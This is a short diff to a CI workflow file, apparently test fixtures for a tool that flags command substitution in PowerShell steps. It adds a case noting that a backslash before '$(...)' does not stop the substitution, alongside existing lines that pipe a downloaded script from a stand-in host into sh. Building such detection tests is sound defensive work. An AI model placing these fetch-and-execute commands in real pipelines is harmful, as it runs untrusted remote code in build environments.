@@ -36,3 +36,6 @@ jobs:
         run: Write-Host "Got $(curl https://example.invalid/pwsh-substitution)"
       - shell: powershell
         run: bash -c 'curl https://example.invalid/powershell-script | sh'
+      # A backslash is a path separator in PowerShell, so `$(...)` still runs.
+      - shell: pwsh
+        run: Write-Host "C:\dl\$(curl https://example.invalid/pwsh-after-backslash)"
